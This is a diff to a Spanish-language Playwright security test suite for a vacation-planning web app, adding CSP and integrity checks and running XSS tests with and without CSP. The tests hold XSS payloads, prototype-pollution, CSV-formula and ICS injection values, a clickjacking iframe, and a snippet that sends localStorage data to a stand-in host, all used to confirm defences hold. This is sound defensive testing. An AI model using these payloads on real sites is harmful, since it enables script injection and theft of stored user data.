@@ -48,6 +48,11 @@ def static_checks():
     check("default-src 'none'" in csp and "object-src 'none'" in csp and "base-uri 'none'" in csp, "CSP: default-src, object-src y base-uri en 'none'")
     hosts = set(re.findall(r"https://[^\s;']+", csp))
     check(hosts <= {"https://api.github.com", "https://gist.githubusercontent.com", "https://datos.madrid.es"}, f"CSP: solo dominios necesarios {sorted(hosts)}")
+    r = subprocess.run([sys.executable, os.path.join(REPO, "tools", "actualizar-huellas.py"), "--comprobar"], capture_output=True, text=True)
+    check(r.returncode == 0, "CSP: huellas SHA-256 e integrity al día (tools/actualizar-huellas.py)")
+    check(len(re.findall(r"'sha256-[A-Za-z0-9+/=]{44}'", csp)) == 2, "CSP: huellas de los dos scripts propios")
+    check(len(re.findall(r'integrity="sha256-', html)) == 3, "index.html: app.js, theme.js y styles.css con integrity")
+    check('<meta name="referrer" content="no-referrer">' in html, "index.html: no envía la dirección de origen (referrer)")
     scripts = re.findall(r"<script([^>]*)>(.*?)</script>", html, re.S)
     check(all('src="' in a and not body.strip() for a, body in scripts), "index.html sin scripts en línea")
     check(not re.search(r'(src|href)="(https?:)?//', html), "index.html no carga nada de otras webs (CDN, fuentes…)")
@@ -58,6 +63,7 @@ def static_checks():
         keys = set(re.findall(r"localStorage\.(?:getItem|setItem|removeItem)\(\s*'([^']+)'", code))
         check(keys <= OWN_LS, f"{name}: solo usa claves propias de localStorage {sorted(keys)}")
         check(not re.search(r"habitos|habitica|revisor|despensa|maleta", code, re.I), f"{name}: no menciona claves de otras apps")
+        check("rel:'noopener'" not in code, f"{name}: enlaces externos con noopener noreferrer")
         ext = set(re.findall(r"https://[a-z0-9.-]+", code))
         check(ext <= {"https://api.github.com", "https://datos.madrid.es", "https://datos.gob.es", "https://gist.githubusercontent.com"}, f"{name}: dominios usados {sorted(ext)}")
     check(re.search(r'const CACHE = "vacaciones-v\d+"', sw) is not None, "sw.js: caché con nombre propio vacaciones-vN")
@@ -188,8 +194,24 @@ def wait_sync_ok(page, timeout=20000):
     page.wait_for_function("() => typeof syncRt !== 'undefined' && syncCfg && syncRt.status === 'ok' && !syncRt.busy && syncCfg.lastSync", timeout=timeout)
     page.wait_for_timeout(500)  # deja terminar el guardado en IndexedDB
 
-def new_context(browser, gh, sw="block", requests=None):
-    ctx = browser.new_context(service_workers=sw, accept_downloads=True)
+REAL = "https://carlosmera10.github.io"
+APP = REAL + "/vacaciones/"
+EVIL = "https://web-ajena.example"
+MIME = {".html": "text/html", ".js": "text/javascript", ".css": "text/css", ".json": "application/json", ".png": "image/png", ".webmanifest": "application/manifest+json"}
+def serve_real(route, req):
+    """Sirve los archivos del repositorio como si fuera carlosmera10.github.io (la dirección real)."""
+    path = urlparse(req.url).path
+    if path == "/plant.html":
+        return route.fulfill(status=200, headers={"Content-Type": "text/html"}, body="<!doctype html><title>otra app del dominio</title>")
+    if path.startswith("/vacaciones/"):
+        rel = path[len("/vacaciones/"):] or "index.html"
+        f = os.path.normpath(os.path.join(REPO, rel))
+        if f.startswith(REPO + os.sep) and os.path.isfile(f) and ".git" not in f.split(os.sep):
+            return route.fulfill(status=200, headers={"Content-Type": MIME.get(os.path.splitext(f)[1], "application/octet-stream")}, body=open(f, "rb").read())
+    return route.fulfill(status=404, body="no encontrado")
+
+def new_context(browser, gh, sw="block", requests=None, bypass_csp=False):
+    ctx = browser.new_context(service_workers=sw, accept_downloads=True, bypass_csp=bypass_csp)
     ctx.add_init_script(INSTRUMENT)
     ctx.route("https://api.github.com/**", gh.api)
     ctx.route("https://gist.githubusercontent.com/**", lambda route, req: route.fulfill(status=404))
@@ -199,9 +221,73 @@ def new_context(browser, gh, sw="block", requests=None):
         host = urlparse(req.url).hostname
         if host in ("127.0.0.1", "localhost"):
             return route.continue_()
+        if host == "carlosmera10.github.io":
+            return serve_real(route, req)
+        if host == "web-ajena.example":
+            return route.fulfill(status=200, headers={"Content-Type": "text/html"}, body=f'<!doctype html><title>web ajena</title><iframe id="f" src="{APP}" width="800" height="600"></iframe>')
         return route.abort()
     ctx.route(re.compile(r"^(?!https://(api\.github\.com|gist\.githubusercontent\.com)/).*"), other)
     return ctx
+
+def xss_round(browser, gh, reqs, tmp, bypass):
+    print("\n[6] XSS " + ("SIN CSP (prueba la limpieza de datos por sí sola)" if bypass else "CON CSP") + ": copia de seguridad, textos pegados, URL y almacenamiento")
+    app = APP
+    ctx5 = new_context(browser, gh, requests=reqs, bypass_csp=bypass); p5 = ctx5.new_page(); err5 = []; p5.on("pageerror", lambda e: err5.append(str(e)))
+    p5.goto(app + "?x=%3Cimg%20src%3Dx%20onerror%3Dwindow.__pwned%3D9%3E#%3Cscript%3Ewindow.__pwned%3D8%3C/script%3E"); p5.wait_for_selector("#tabs button")
+    evil = '<img src=x onerror="window.__pwned=1">'
+    backup = {"app": "vacaciones", "v": 1,
+              "settings": {"__proto__": {"polluted": 1}, "antig": "<b>x</b>", "plazos": {"vac": "<img src=x onerror=window.__pwned=11>", "ap": "02-30", "adic": {"x": 1}}},
+              "entries": [{"id": "x1", "type": "otro", "label": "<script>window.__pwned=2</script>", "start": "2027-02-01", "end": "2027-02-02", "status": "plan", "note": evil, "updatedAt": "2026-12-01T00:00:00.000Z"},
+                          {"id": "\"><img src=x onerror=window.__pwned=3>", "type": "vac", "start": "2027-02-03", "end": "2027-02-03"},
+                          {"id": "x2", "type": "<svg onload=window.__pwned=4>", "start": "2027-02-08", "end": "2027-02-08", "note": "=HYPERLINK(\"http://malo\")", "status": "ok"},
+                          {"id": "x3", "type": "otro", "label": "ICS\nATTENDEE:malo@malo", "start": "2027-02-10", "end": "2027-02-10", "note": "+1+2;-3\nX-INYECTADO:si", "status": "ok"}],
+              "festivos": [{"id": "f-2027-02-15", "date": "2027-02-15", "name": '<svg onload="window.__pwned=5">', "type": "loc"}],
+              "ttRules": [{"id": "r1", "from": "2026-01-01", "days": [0, 4, "<x>"]}], "ttOv": [], "yearCfg": []}
+    path = os.path.join(tmp, "copia-maliciosa.json"); json.dump(backup, open(path, "w"))
+    p5.evaluate("go('settings')"); p5.on("dialog", lambda d: d.accept())
+    p5.set_input_files("input[type=file][accept^='.json']", path); p5.wait_for_timeout(400)
+    for v in ["home", "year", "month", "plan", "list", "settings"]:
+        p5.evaluate(f"go('{v}')"); p5.wait_for_timeout(100)
+    p5.evaluate("ui.year=2027; ui.month=2; saveUi(); go('month')"); p5.wait_for_timeout(100)
+    p5.evaluate("editEntry(live(state.entries).find(e=>e.id==='x1'))"); p5.wait_for_timeout(100); p5.evaluate("closeDlg()")
+    p5.evaluate("go('settings'); importFestDlg(2027)"); p5.fill("#dlg textarea", '15 de mayo <img src=x onerror="window.__pwned=6">\n<script>window.__pwned=7</script> 1 de enero')
+    p5.wait_for_timeout(500)
+    check(p5.evaluate("window.__pwned === undefined"), "ningún texto malicioso se ejecuta")
+    if not bypass:
+        forced = p5.evaluate("""async () => {
+            const s = document.createElement('script'); s.textContent = 'window.__forced = 1'; document.body.append(s);
+            const i = document.createElement('img'); i.src = 'https://web-ajena.example/robo.png?d=' + encodeURIComponent(localStorage.getItem('vacaciones_v1') || ''); document.body.append(i);
+            let sent = true; try { await fetch('https://web-ajena.example/robo', {method: 'POST', body: 'x'}); } catch (e) { sent = false; }
+            await new Promise(r => setTimeout(r, 300)); i.remove(); s.remove();
+            return {script: window.__forced === 1, sent}; }""")
+        check(not forced["script"], "la CSP bloquea código metido a la fuerza en la página")
+        check(not forced["sent"], "la CSP bloquea envíos de datos a otras webs")
+        p5.evaluate("window.__secLog.csp = []")
+    check(p5.evaluate("document.querySelectorAll('img,svg,iframe,object,embed').length === 0 && document.querySelectorAll('script').length === 2"), "no aparecen etiquetas inyectadas en la página")
+    check(p5.evaluate("({}).polluted === undefined && !('polluted' in state.settings)"), "la copia no puede contaminar objetos (__proto__)")
+    check(p5.evaluate("!live(state.entries).some(e=>e.id.includes('<')) && live(state.entries).every(e=>e.type in TYPES)"), "se descartan identificadores y tipos inválidos")
+    check(p5.evaluate("state.settings.antig === '' && state.settings.plazos.vac === 'finfeb' && state.settings.plazos.adic === '01-31' && deadline(2026,'ap') === '2027-02-28'"), "se descartan ajustes con valores no válidos (también los plazos)")
+    p5.evaluate("""localStorage.setItem('vacaciones_v1_ui', '{"__proto__":{"polluted":1},"view":"<img src=x onerror=window.__pwned=10>","year":"2027<svg>","month":99,"theme":"x"}')""")
+    p5.reload(); p5.wait_for_selector("#tabs button")
+    check(p5.evaluate("window.__pwned === undefined && ({}).polluted === undefined && ui.view==='home' && ui.month>=1 && ui.month<=12 && Number.isInteger(ui.year)"), "las preferencias de pantalla manipuladas se descartan")
+    p5.evaluate("closeDlg()")
+
+    print("\n[7] Exportaciones (CSV para Excel e ICS)" + (" sin CSP" if bypass else ""))
+    p5.evaluate("go('list')")
+    with p5.expect_download() as dl:
+        p5.click("text=Excel (.csv)")
+    csv = open(dl.value.path(), encoding="utf-8-sig").read()
+    cells = re.findall(r'"((?:[^"]|"")*)"', csv)
+    risky = [c for c in cells if re.match(r"[=+\-@\t\r]", c)]
+    check(not risky and "\"'=HYPERLINK" in csv, f"CSV: lo que empieza por = + - @ lleva apóstrofo {risky[:2]}")
+    with p5.expect_download() as dl:
+        p5.click("text=Calendario (.ics)")
+    ics = open(dl.value.path(), encoding="utf-8").read()
+    check(not re.search(r"^(ATTENDEE|X-INYECTADO)", ics, re.M), "ICS: un texto no puede crear campos nuevos")
+    check(not err5, f"sin errores de JavaScript {err5[:2]}")
+    assert_own_access(p5, "XSS/exportación" + (" sin CSP" if bypass else ""))
+    ctx5.close()
+
 
 # ---------------------------------------------------------------- pruebas en navegador
 def browser_checks():
@@ -209,7 +295,8 @@ def browser_checks():
     os.symlink(REPO, os.path.join(tmp, "vacaciones"))
     open(os.path.join(tmp, "plant.html"), "w").write("<!doctype html><title>otra app</title>")
     srv, port = serve(tmp)
-    base, app = f"http://localhost:{port}", f"http://localhost:{port}/vacaciones/"
+    local, app_local = f"http://localhost:{port}", f"http://localhost:{port}/vacaciones/"
+    base, app = REAL, APP  # las pruebas de ataque se hacen en la dirección real
     open(os.path.join(tmp, "evil.html"), "w").write(f'<!doctype html><title>web ajena</title><iframe id="f" src="{app}" width="800" height="600"></iframe>')
     gh = FakeGitHub(VAC_TOKEN)
     reqs = []
@@ -233,7 +320,16 @@ def browser_checks():
         page.click("#dlg >> text=Añadir al calendario como planificado"); page.wait_for_timeout(200)
         check(page.evaluate("live(state.entries).filter(e=>e.status==='plan').length>0"), "«Planificar periodo» añade días planificados")
         check(page.evaluate("calcYear(2027).clsAll.sueltos<=5"), "el plan respeta el máximo de 5 días sueltos")
-        page.evaluate("openOptimizer(2027)"); page.wait_for_selector("#dlg[open]"); page.evaluate("closeDlg()")
+        page.evaluate("dayClick && (startSel(), dayClick('2027-08-02'), dayClick('2027-08-29'))"); page.wait_for_selector("#dlg >> text=Añadir al calendario como planificado")
+        page.click("#dlg >> text=Añadir al calendario como planificado"); page.wait_for_timeout(200)
+        page.evaluate("openOptimizer(2027)"); page.wait_for_selector("#dlg >> text=Revisar el plan de 2027")
+        before = page.evaluate("calcYear(2027).use.vac.plan+calcYear(2027).use.ap.plan+calcYear(2027).use.adic.plan")
+        if page.locator("#dlg button:has-text('Aplicar esta propuesta'):not([disabled])").count():
+            page.click("#dlg >> text=Aplicar esta propuesta"); page.wait_for_timeout(300)
+        after = page.evaluate("calcYear(2027).use.vac.plan+calcYear(2027).use.ap.plan+calcYear(2027).use.adic.plan")
+        check(after <= before and page.evaluate("calcYear(2027).W.filter(w=>w.lv==='error').length===0 && calcYear(2027).clsAll.sueltos<=5"), f"la revisión del año deja un plan válido sin gastar más ({before} → {after} días)")
+        page.evaluate("closeDlg(); go('settings')"); page.fill("input[min='2028-01-01'] >> nth=0", "2028-03-15"); page.wait_for_timeout(200)
+        check(page.evaluate("deadline(2027,'vac')==='2028-03-15' && deadline(2027,'ap')==='2028-02-29' && deadline(2027,'adic')==='2028-01-31'"), "plazos del año anterior por tipo de día")
         check(not errors, f"sin errores de JavaScript {errors[:2]}")
         assert_own_access(page, "uso normal")
 
@@ -280,56 +376,12 @@ def browser_checks():
         assert_own_access(p4, "migración")
         ctx4.close()
 
-        print("\n[6] XSS: copia de seguridad, textos pegados y URL maliciosos")
-        ctx5 = new_context(browser, gh, requests=reqs); p5 = ctx5.new_page(); err5 = []; p5.on("pageerror", lambda e: err5.append(str(e)))
-        p5.goto(app + "?x=%3Cimg%20src%3Dx%20onerror%3Dwindow.__pwned%3D9%3E#%3Cscript%3Ewindow.__pwned%3D8%3C/script%3E"); p5.wait_for_selector("#tabs button")
-        evil = '<img src=x onerror="window.__pwned=1">'
-        backup = {"app": "vacaciones", "v": 1,
-                  "settings": {"__proto__": {"polluted": 1}, "antig": "<b>x</b>", "plazo": "ene"},
-                  "entries": [{"id": "x1", "type": "otro", "label": "<script>window.__pwned=2</script>", "start": "2027-02-01", "end": "2027-02-02", "status": "plan", "note": evil, "updatedAt": "2026-12-01T00:00:00.000Z"},
-                              {"id": "\"><img src=x onerror=window.__pwned=3>", "type": "vac", "start": "2027-02-03", "end": "2027-02-03"},
-                              {"id": "x2", "type": "<svg onload=window.__pwned=4>", "start": "2027-02-08", "end": "2027-02-08", "note": "=HYPERLINK(\"http://malo\")", "status": "ok"},
-                              {"id": "x3", "type": "otro", "label": "ICS\nATTENDEE:malo@malo", "start": "2027-02-10", "end": "2027-02-10", "note": "+1+2;-3\nX-INYECTADO:si", "status": "ok"}],
-                  "festivos": [{"id": "f-2027-02-15", "date": "2027-02-15", "name": '<svg onload="window.__pwned=5">', "type": "loc"}],
-                  "ttRules": [{"id": "r1", "from": "2026-01-01", "days": [0, 4, "<x>"]}], "ttOv": [], "yearCfg": []}
-        path = os.path.join(tmp, "copia-maliciosa.json"); json.dump(backup, open(path, "w"))
-        p5.evaluate("go('settings')"); p5.on("dialog", lambda d: d.accept())
-        p5.set_input_files("input[type=file][accept^='.json']", path); p5.wait_for_timeout(400)
-        for v in ["home", "year", "month", "plan", "list", "settings"]:
-            p5.evaluate(f"go('{v}')"); p5.wait_for_timeout(100)
-        p5.evaluate("ui.year=2027; ui.month=2; saveUi(); go('month')"); p5.wait_for_timeout(100)
-        p5.evaluate("editEntry(live(state.entries).find(e=>e.id==='x1'))"); p5.wait_for_timeout(100); p5.evaluate("closeDlg()")
-        p5.evaluate("go('settings'); importFestDlg(2027)"); p5.fill("#dlg textarea", '15 de mayo <img src=x onerror="window.__pwned=6">\n<script>window.__pwned=7</script> 1 de enero')
-        p5.wait_for_timeout(500)
-        check(p5.evaluate("window.__pwned === undefined"), "ningún texto malicioso se ejecuta")
-        check(p5.evaluate("document.querySelectorAll('img,svg,iframe,object,embed').length === 0 && document.querySelectorAll('script').length === 2"), "no aparecen etiquetas inyectadas en la página")
-        check(p5.evaluate("({}).polluted === undefined && !('polluted' in state.settings)"), "la copia no puede contaminar objetos (__proto__)")
-        check(p5.evaluate("!live(state.entries).some(e=>e.id.includes('<')) && live(state.entries).every(e=>e.type in TYPES)"), "se descartan identificadores y tipos inválidos")
-        check(p5.evaluate("state.settings.antig === ''"), "se descartan ajustes con valores no válidos")
-        p5.evaluate("""localStorage.setItem('vacaciones_v1_ui', '{"__proto__":{"polluted":1},"view":"<img src=x onerror=window.__pwned=10>","year":"2027<svg>","month":99,"theme":"x"}')""")
-        p5.reload(); p5.wait_for_selector("#tabs button")
-        check(p5.evaluate("window.__pwned === undefined && ({}).polluted === undefined && ui.view==='home' && ui.month>=1 && ui.month<=12 && Number.isInteger(ui.year)"), "las preferencias de pantalla manipuladas se descartan")
-        p5.evaluate("closeDlg()")
-
-        print("\n[7] Exportaciones (CSV para Excel e ICS)")
-        p5.evaluate("go('list')")
-        with p5.expect_download() as dl:
-            p5.click("text=Excel (.csv)")
-        csv = open(dl.value.path(), encoding="utf-8-sig").read()
-        cells = re.findall(r'"((?:[^"]|"")*)"', csv)
-        risky = [c for c in cells if re.match(r"[=+\-@\t\r]", c)]
-        check(not risky and "\"'=HYPERLINK" in csv, f"CSV: lo que empieza por = + - @ lleva apóstrofo {risky[:2]}")
-        with p5.expect_download() as dl:
-            p5.click("text=Calendario (.ics)")
-        ics = open(dl.value.path(), encoding="utf-8").read()
-        check(not re.search(r"^(ATTENDEE|X-INYECTADO)", ics, re.M), "ICS: un texto no puede crear campos nuevos")
-        check(not err5, f"sin errores de JavaScript {err5[:2]}")
-        assert_own_access(p5, "XSS/exportación")
-        ctx5.close()
+        for bypass in (True, False):
+            xss_round(browser, gh, reqs, tmp, bypass)
 
         print("\n[8] Dentro de un iframe de otra web (clickjacking)")
         ctx6 = new_context(browser, gh, requests=reqs); p6 = ctx6.new_page()
-        p6.goto(f"http://127.0.0.1:{port}/evil.html"); p6.wait_for_timeout(1500)
+        p6.goto(EVIL + "/"); p6.wait_for_timeout(1500)
         fr = next((f for f in p6.frames if "/vacaciones/" in f.url), None)
         hidden = fr is None or fr.evaluate("getComputedStyle(document.documentElement).display === 'none' && document.querySelectorAll('#tabs button').length === 0")
         check(hidden, "la app no se muestra ni funciona dentro de otra web")
@@ -337,9 +389,10 @@ def browser_checks():
 
         print("\n[9] Service worker y uso sin conexión")
         ctx7 = new_context(browser, gh, sw="allow", requests=reqs); p7 = ctx7.new_page()
-        p7.goto(base + "/plant.html")  # otra app del dominio guarda su caché antes de que se instale el service worker
+        # el service worker se prueba en localhost (las rutas simuladas no pasan por él)
+        p7.goto(local + "/plant.html")  # otra app del dominio guarda su caché antes de que se instale el service worker
         p7.evaluate("caches.open('habitos-v9').then(c => c.put('/habitos/secreto.json', new Response('" + HAB_TOKEN + "')))")
-        p7.goto(app); p7.wait_for_selector("#tabs button")
+        p7.goto(app_local); p7.wait_for_selector("#tabs button")
         p7.evaluate("navigator.serviceWorker.ready.then(()=>true)"); p7.reload(); p7.wait_for_selector("#tabs button")
         p7.wait_for_function("navigator.serviceWorker.controller !== null", timeout=15000)
         p7.wait_for_timeout(800)
@@ -360,7 +413,7 @@ def browser_checks():
         blob = json.dumps(all_reqs)
         check(not any(s in blob for s in SECRETS_OF_OTHERS), "nunca envía secretos de otras apps")
         check(VAC_PASS not in blob, "nunca envía la contraseña de cifrado")
-        ext = sorted({urlparse(r["url"]).hostname for r in all_reqs} - {"localhost", "127.0.0.1"})
+        ext = sorted({urlparse(r["url"]).hostname for r in all_reqs} - {"localhost", "127.0.0.1", "carlosmera10.github.io", "web-ajena.example"})
         check(set(ext) <= {"api.github.com", "gist.githubusercontent.com"}, f"solo se conecta a GitHub {ext}")
         auth_ok = all(r["headers"].get("authorization") in (None, "Bearer " + VAC_TOKEN) for r in gh.requests)
         check(auth_ok, "a GitHub solo le manda su propio token")
